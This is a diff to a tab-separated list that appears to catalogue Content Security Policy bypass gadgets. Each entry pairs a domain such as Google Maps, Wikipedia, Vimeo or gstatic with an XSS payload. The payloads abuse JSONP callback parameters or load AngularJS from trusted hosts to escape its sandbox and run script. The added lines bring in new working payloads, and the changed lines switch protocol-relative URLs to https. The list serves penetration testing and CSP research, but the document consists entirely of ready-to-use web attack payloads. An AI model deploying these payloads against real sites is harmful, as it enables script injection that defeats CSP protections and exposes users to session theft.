@@ -75,6 +75,7 @@ availability.loadbee.com	<script src="https://availability.loadbee.com/v3/ean/1/
 bildirt.com	<script src="https://bildirt.com/wp-json?_jsonp=window.alert"></script>
 boards.greenhouse.io	<script src="https://boards.greenhouse.io/uncacheable_attributes/presigned_fields?callback=window.alert"></script>
 bookmark.hatenaapis.com	<script src="https://bookmark.hatenaapis.com/count/entry?url=x&callback=window.alert"></script>
+books.google.com	<script src="https://books.google.com/books?callback=alert&bibkeys=ISBN%3A0451526538&jscmd=viewapi"></script>
 buy.tinypass.com	<script src="https://buy.tinypass.com/api/v3/anon/template/loadTemplateContext?callback=alert"></script>
 c.dun.163.com	<script src="https://c.dun.163.com/api/v2/getconf?iv=5&callback=window.alert"></script>
 c.y.qq.com	<script src="https://c.y.qq.com/v8/fcg-bin/v8.fcg?notice=0&format=jsonp&channel=singer&page=list&jsonpCallback=window.alert"></script>
@@ -87,6 +88,7 @@ cdn.jsdelivr.net	<script src="https://cdn.jsdelivr.net/combine/gh/moment/moment@
 cdn.jsdelivr.net	<script src="https://cdn.jsdelivr.net/gh/renniepak/xss/xss.js"></script>
 cdn.jsdelivr.net	<script src="https://cdn.jsdelivr.net/npm/angular@1.8.3/angular.min.js"></script><div ng-app><img src=x ng-on-error="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 cdn.jsdelivr.net	<script src="https://cdn.jsdelivr.net/npm/htmx.org"></script><any hx-trigger="x[1)}),alert(origin)//]">
+cdn.shopify.com	<body ng-app ng-csp><script src="https://cdn.shopify.com/s/files/1/0225/6463/t/1/assets/angular.min.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 cdn.shopify.com	<script src="https://cdn.shopify.com/s/files/1/0714/7936/1848/files/a.js"></script>
 cdn.staticfile.org	<script src="https://cdn.staticfile.org/angular.js/1.8.3/angular.min.js"></script><div ng-app><img src=x ng-on-error="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 cdn.syncfusion.com	<body ng-app ng-csp><script src="https://cdn.syncfusion.com/js/assets/external/angular.min.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
@@ -137,7 +139,8 @@ dreamwater.com.tr	<script src="https://dreamwater.com.tr/wp-json?_jsonp=window.a
 drivefrontend-pa.clients6.google.com	<script src="https://drivefrontend-pa.clients6.google.com/v1/changes:getLargestChangeId?callback=alert(1)"></script>
 dynamic.criteo.com	<script src="https://dynamic.criteo.com/js/ld/s2s.js?p=1&c=1&j=alert"></script>
 e.cquotient.com	<script src="https://e.cquotient.com/recs/bflp-Wells/cart_recomender?callback=alert"></script>
-elysiumwebsite.s3.amazonaws.com	<body ng-app ng-csp><script src="//elysiumwebsite.s3.amazonaws.com/uploads/blog-media/rockstar/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+elysiumwebsite.s3.amazonaws.com	<body ng-app ng-csp><script src="https://elysiumwebsite.s3.amazonaws.com/uploads/blog-media/rockstar/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+en.wikipedia.org	<script src="https://en.wikipedia.org/w/api.php?action=opensearch&format=json&limit=5&callback=window.alert&search=renniepak"></script>
 eu.battle.net	<script src="https://eu.battle.net/support/update/json?callback=window.alert"></script>
 fast.wistia.com	<script src="https://fast.wistia.com/embed/medias/o75jtw7654.json?callback=window.alert"></script>
 fast.wistia.net	<script src="https://fast.wistia.net/embed/medias/ks6qp1q2fn.json?callback=window.alert"></script>
@@ -152,12 +155,13 @@ global.apis.naver.com	<script src="https://global.apis.naver.com/commentBox/cbox
 go.dev	<script src="https://go.dev/blog/.json?jsonp=window.alert"></script>
 go.recordedfuture.com	<script src="https://go.recordedfuture.com/index.php/form/getForm?munchkinId=x&form=1&callback=alert"></script>
 go.snyk.io	<script src="https://go.snyk.io/index.php/form/getForm?munchkinId=677-THP-415&form=1461&callback=alert"></script>
-google.com	<script src="https://google.com/complete/search?client=chrome&jsonp=alert(1)"></script>
+google.com	<script src="https://google.com/complete/search?client=chrome&jsonp=alert"></script>
+google.ru	<script src="https://google.ru/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(1)%3B%2F%2F"></script>
 graph.facebook.com	<script src="https://graph.facebook.com/?id=1337&callback=window.alert"></script>
 graph.instagram.com	<script src=https://graph.instagram.com/logging_client_events?callback=window.alert></script>
 graph.whatsapp.net	<script src="https://graph.whatsapp.net/wa_qpl_data?callback=window.alert"></script>
 gravatar.com	<script src="https://gravatar.com/930fc2e7cd239606c398bff5b5fc12e7.json?callback=window.alert"></script>
-gstatic.com	<body ng-app ng-csp><script src="//gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
+gstatic.com	<body ng-app ng-csp><script src="https://gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 gstatic.com	<script src='https://gstatic.com/recaptcha/about/js/main.min.js'></script><img src=x ng-on-error='$event.target.ownerDocument.defaultView.alert(1)'>
 gum.criteo.com	<script src="https://gum.criteo.com/sync?c=123&r=2&a=1&j=window.alert"></script>
 hcaptcha.com	<script src="https://hcaptcha.com/1/api.js?onload=alert&render=explicit"></script>
@@ -170,7 +174,7 @@ improvedigital.com	<script src="https://improvedigital.com/wp-json?_jsonp=window
 ims-na1.adobelogin.com	<script src="https://ims-na1.adobelogin.com/ims/validate_token/v1?callback=alert"></script>
 info.cloudflare.com	<script src="https://info.cloudflare.com//index.php/form/getForm?munchkinId=194-VVC-221&form=1077&callback=alert"></script>
 info.elastic.co	<script src="https://info.elastic.co/index.php/form/getForm?munchkinId=813-MAM-392&form=6196&callback=alert"></script>
-inno.blob.core.windows.net	<body ng-app ng-csp><script src="//inno.blob.core.windows.net/new/libs/AngularJS/1.2.1/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+inno.blob.core.windows.net	<body ng-app ng-csp><script src="https://inno.blob.core.windows.net/new/libs/AngularJS/1.2.1/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
 investor.coinbase.com	<script src="https://investor.coinbase.com/feed/People.svc/GetPeopleList?callback=confirm(document.domain);"></script>
 ipinfo.io	<script src="https://ipinfo.io/?format=jsonp&callback=alert"></script>
 ipv4.d.adroll.com	<script src="https://ipv4.d.adroll.com/user_attrs?jsonp=window.alert(window.origin)"></script>
@@ -194,14 +198,19 @@ makroo.com	<script src="https://makroo.com/wp-json?_jsonp=alert"></script>
 mango.buzzfeed.com	<script src="https://mango.buzzfeed.com/polls/service/editorial/post?poll_id=121996521&result_id=1&callback=alert(1)%2f%2f"></script>
 maps-api-ssl.google.com	<script src="https://maps-api-ssl.google.com/maps/api/js?callback=alert(1337)"></script>
 maps.google.com	<script src="https://maps.google.com/maps/api/js?sensor=false&callback=alert(1)"></script>
+maps.google.com	<script src="https://maps.google.com/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(1)%3B%2F%2F"></script>
 maps.google.de	<script src="https://maps.google.de/maps/api/js?sensor=false&callback=alert(1)"></script>
+maps.google.de	<script src="https://maps.google.de/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(1)%3B%2F%2F"></script>
 maps.google.lv	<script src="https://maps.google.lv/maps/api/js?sensor=false&callback=alert(1)"></script>
 maps.google.ru	<script src="https://maps.google.ru/maps/api/js?sensor=false&callback=alert(1)"></script>
+maps.google.ru	<script src="https://maps.google.ru/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(1)%3B%2F%2F"></script>
 maps.googleapis.com	<script src="https://maps.googleapis.com/maps/api/js?callback=alert(1337)"></script>
+maps.googleapis.com	<script src="https://maps.googleapis.com/maps/api/js/GeoPhotoService.GetMetadata?callback=alert"></script>
 maps.googleapis.com	<script src="https://maps.googleapis.com/maps/vt?pb=%211m4%211m3%211i10%212i724%213i439%211m4%211m3%211i10%212i720%213i440%211m4%211m3%211i10%212i720%213i441%211m4%211m3%211i10%212i721%213i440%211m4%211m3%211i10%212i721%213i441%211m4%211m3%211i10%212i722%213i440%211m4%211m3%211i10%212i722%213i441%211m4%211m3%211i10%212i723%213i440%211m4%211m3%211i10%212i723%213i441%211m4%211m3%211i10%212i724%213i440%211m4%211m3%211i10%212i724%213i441%212m3%211e0%212sm%213i773537128%213m13%212sen%213sIN%215e18%2112m5%211e68%212m2%211sset%212sRoadmap%214e2%2112m3%211e37%212m1%211ssmartmaps%214e3%2112m1%215b1%2123i46991212%2123i47054750&callback=alert(10)//&client=google-maps-pro&token=124706"></script>
 mc.yandex.ru	<script src="https://mc.yandex.ru/watch/9528925/1?wmode=5&callback=alert"></script>
 monitoring.clients6.google.com	<script src="https://monitoring.clients6.google.com/v3/projects/gen-lang-client-1/groups?callback=alert(1)"></script>
 mouseflow.com	<script src="https://mouseflow.com/wp-json?_jsonp=window.alert"></script>
+mts0.googleapis.com	<script src="https://mts0.googleapis.com/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(1)%3B%2F%2F"></script>
 mts1.googleapis.com	<script src="https://mts1.googleapis.com/mapslt/ft?hl=en&lyrs=ft&x=1&y=1&z=1&src=apiv3&callback=alert(1)"></script>
 na5.thunderhead.com	<script src="https://na5.thunderhead.com/one/rt/web/v1/ONE-P897OSQPQO-1516?callback=window.alert(window.origin)"></script>
 njkqvifkj7ta6kg86wczisp36m8d01mg.edns.ip-api.com	<script src="https://njkqvifkj7ta6kg86wczisp36m8d01mg.edns.ip-api.com/json?callback=alert(1)"></script>
@@ -219,6 +228,7 @@ openx.com	<script src="https://openx.com/wp-json?_jsonp=window.alert"></script>
 p.cquotient.com	<script src="https://p.cquotient.com/pebble?tla=bbrk-HemaNL&callback=window.alert"></script>
 page.gitlab.com	<script src="https://page.gitlab.com/index.php/form/getForm?munchkinId=194-VVC-221&form=1077&callback=alert"></script>
 pages.nist.gov	<body ng-app ng-csp><script src="https://pages.nist.gov/opensource/js/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+partner.googleadservices.com	<script src="https://partner.googleadservices.com/gampad/ads?gdfp_req=1&output=json_html&iu=%2F32173961%2Fdesktop%2Ffrontpage%2Flisting&sz=300x250&url=https%3A%2F%2Fwww.reddit.com%2F&vrg=147&callback=alert"></script>
 partner.googleadservices.com	<script src="https://partner.googleadservices.com/gampad/cookie.js?domain=x&callback=window.alert&client=ca-pub-3374367632700222"></script>
 passport.baidu.com	<script src="https://passport.baidu.com/channel/unicast?callback=alert"></script>
 places.googleapis.com	<script src="https://places.googleapis.com/v1/places:autocomplete?callback=alert(1)"></script>
@@ -251,6 +261,7 @@ s.fqtag.com	<script src="https://s.fqtag.com/b?callback=alert(1)"></script>
 s.swiftypecdn.com	<script src="https://s.swiftypecdn.com/install/v2/config/N-DNg_K55_uKdDgRwnR-.json?callback=window.alert"></script>
 s.yimg.jp	<body ng-app ng-csp><script src="https://s.yimg.jp/images/jpnews/cre/owned_media/v2/js/angular.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
 s.ytimg.com	<body ng-app ng-csp><script src="https://s.ytimg.com/yts/jslib/angular.min-vfl8oYsy-.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
+s3-eu-west-1.amazonaws.com	<body ng-app ng-csp><script src="https://s3-eu-west-1.amazonaws.com/staticancpa/js/angular.min.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 sanalofisonline.com	<script src="https://sanalofisonline.com/wp-json?_jsonp=window.alert"></script>
 searchserverapi1.com	<script src="https://searchserverapi1.com/getresults?api_key=4I5Z1z9w9Z&&output=jsonp&callback=alert(1)"></script>
 search.yahoo.com	<script src="https://search.yahoo.com/sugg/gossip/gossip-us-ura/?f=1&.crumb=wYtclSpdh3r&output=sd1&command=&pq=&l=1&bm=3&appid=exp-ats1.l7.search.vip.ir2.yahoo.com&t_stmp=1571806738592&nresults=10&bck=1he6d8leq7ddu%26b%3D3%26s%3Dcb&csrcpvid=8wNpljk4LjEYuM1FXaO1vgNfMTk1LgAAAAA5E2a9&vtestid=&mtestid=&spaceId=1197804867&callback=confirm"></script>
@@ -267,7 +278,7 @@ soundcloud.com	<script src="https://soundcloud.com/oembed?format=js&callback=ale
 speller.yandex.net	<script src="https://speller.yandex.net/services/spellservice.json/checkText?text=123&callback=alert(1)"></script>
 srv.buysellads.com	<script src="https://srv.buysellads.com/ads/CEBICK3M.json?callback=alert"></script>
 srv.carbonads.net	<script src="https://srv.carbonads.net/ads/x.json?callback=alert"></script>
-ssl.gstatic.com	<body ng-app ng-csp><script src="//ssl.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
+ssl.gstatic.com	<body ng-app ng-csp><script src="https://ssl.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 sso.bytedance.com	<script src="https://sso.bytedance.com/watermark/?callback=window.alert"></script>
 st3.zoom.us	<script src="https://st3.zoom.us/static/6.2.7600/js/lib/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 static.parastorage.com	<body ng-app ng-csp><script src="https://static.parastorage.com/services/third-party/angularjs/1.4.5/angular.min.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
@@ -293,6 +304,7 @@ translate.google.com	<script src="https://translate.google.com/translate_a/eleme
 translate.googleapis.com	<script src="https://translate.googleapis.com/$discovery/rest?version=v3&callback=alert();"></script>
 translate.yandex.net	<script src="https://translate.yandex.net/api/v1.5/tr.json/detect?callback=window.alert"></script>
 trustarc.com	<script src="https://trustarc.com/wp-json?_jsonp=window.alert"></script>
+twitter.github.io	<body ng-app ng-csp><script src="https://twitter.github.io/labella.js/bower_components/angular/angular.min.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 typekit.com	<script src="https://typekit.com/api/v1/json/libraries/full?callback=window.alert"></script>
 udgnoz7mccyaowzp.public.blob.vercel-storage.com	<script src="https://udgnoz7mccyaowzp.public.blob.vercel-storage.com/a-LAZhjxXucrzBiROqCt4bsY3n6srlWP.js"></script>
 ug.alibaba.com	<script src="https://ug.alibaba.com/api/ship/read?callback=window.alert"></script>
@@ -305,6 +317,7 @@ urs.pbs.org	<script src="https://urs.pbs.org/redirect/1/?format=jsonp&callback=a
 usercentrics.eu	<script src="https://usercentrics.eu/wp-json?_jsonp=window.alert"></script>
 vfw.amazon-adsystem.com	<script src="https://vfw.amazon-adsystem.com/dv/proxy/sts.js?jsCallback=%27-window.alert(window.origin)-%27"></script>
 vidyome.com	<script src="https://vidyome.com/wp-json?_jsonp=window.alert"></script>
+vimeo.com	<script src="https://vimeo.com/api/oembed.json/?callback=alert&url=https%3A%2F%2Fvimeo.com%2F76979871"></script>
 vimeo.com	<script src="https://vimeo.com/api/v2/video/1006042481.json?callback=window.alert"></script>
 visitor-service-ap-southeast-2.tealiumiq.com	<script src="https://visitor-service-ap-southeast-2.tealiumiq.com/bupa.au/main/01a0208752750019b0fc6835b72905075002006d009bd?callback=window.alert(window.origin)"></script>
 visitor-service-eu-central-1.tealiumiq.com	<script src="https://visitor-service-eu-central-1.tealiumiq.com/iberostar/main/01a004d90c1d0021df3daa1cfd9405075004f06d009bd?callback=window.alert(window.origin)"></script>
@@ -314,7 +327,6 @@ visualwebsiteoptimizer.com	<script src="https://visualwebsiteoptimizer.com/wp-js
 wb.amap.com	<script src="https://wb.amap.com/channel.php?callback=window.alert"></script>
 widget.usersnap.com	<script src="https://widget.usersnap.com/load/d5abc654-0976-45b9-8074-fa5e721db433?onload=alert"></script>
 widgets.pinterest.com	<script src="https://widgets.pinterest.com/v3/pidgets/boards/ciciwin/hedgehog-squirrel-crafts/pins/?callback=window.alert"></script>
-wikipedia.org	<script src="https://en.wikipedia.org/w/api.php?action=opensearch&format=json&limit=5&callback=window.alert&search=renniepak"></script>
 wordpress.org	<script src="https://wordpress.org/wp-json/wp/v2/posts/?_jsonp=window.alert"></script>
 wse.api.here.com	<script src="https://wse.api.here.com/v8/findsequence2?apiKey=<valid-api-key-here>&jsonCallback=alert(origin);void&mode=TransportModes"></script>
 www-api.ibm.com	<script src="https://www-api.ibm.com/search/typeahead/v1?lang=en&cc=us&query=l&callback=alert%281337%29"></script>
@@ -336,11 +348,12 @@ www.google-analytics.com	<script src="https://www.google-analytics.com/debug/api
 www.google.com	<script src="https://www.google.com/complete/search?client=chrome&jsonp=alert(1)"></script>
 www.google.com	<script src='https://www.google.com/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(10);//'></script>
 www.google.com	<script src='https://www.google.com/recaptcha/about/js/main.min.js'></script><img src=x ng-on-error='$event.target.ownerDocument.defaultView.alert(1)'>
+www.google.de	<script src="https://www.google.de/maps/vt?pb=%211m8%213m7%211m2%211u5376%212u3328%212m2%211u768%212u512%213i5%212m3%211e0%212sm%213i-1%213m3%212sen-IN%213sIN%215e1270%214e4%2111m2%211e2%212b1%2123i72259375%2123i72732929%2123i227337&callback=alert(1)%3B%2F%2F"></script>
 www.googleapis.com	<script src="https://www.googleapis.com/blogger/v3/blogs/1/posts/1?callback=alert(1)"></script>
 www.googleapis.com	<script src="https://www.googleapis.com/books/v1/volumes?q=bug+bounty&callback=alert(1)"></script>
 www.googleapis.com	<script src="https://www.googleapis.com/customsearch/v1?callback=alert(1)"></script>
 www.googletagmanager.com	<script src="https://www.googletagmanager.com/debug/api/vtinfo?gtm_auth=a-0uanYFkML7e3v7Vmxpwg&env_id=env-8&public_id=GTM-TWMCBFD&templates=&callback=alert"></script>
-www.gstatic.com	<body ng-app ng-csp><script src="//www.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
+www.gstatic.com	<body ng-app ng-csp><script src="https://www.gstatic.com/fsn/angular_js-bundle1.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 www.gstatic.com	<script src='https://www.gstatic.com/recaptcha/about/js/main.min.js'></script><img src=x ng-on-error='$event.target.ownerDocument.defaultView.alert(1)'>
 www.hcaptcha.com	<script src="https://www.hcaptcha.com/1/api.js?onload=alert&render=explicit"></script>
 www.indexexchange.com	<script src="https://www.indexexchange.com/wp-json?_jsonp=window.alert"></script>
@@ -368,6 +381,6 @@ yandex.st	<script src="https://yandex.st/jquery/1.8.2/jquery.min.js"></script><s
 yastat.net	<script src="https://yastat.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 yastatic.net	<script src="https://yastatic.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 yoast.com	<script src="https://yoast.com/wp-json?_jsonp=window.alert"></script>
-yuedust.yuedu.126.net	<body ng-app ng-csp><script src="//yuedust.yuedu.126.net/js/components/angular/angular.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
+yuedust.yuedu.126.net	<body ng-app ng-csp><script src="https://yuedust.yuedu.126.net/js/components/angular/angular.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
 yugiohmonstrosdeduelo.blogspot.com	<script src="https://yugiohmonstrosdeduelo.blogspot.com/feeds/posts/summary?callback=alert"></script>
 zhike.help.360.cn	<script src="https://zhike.help.360.cn/api/v1/robotWindow?callback=alert(1)-"></script>
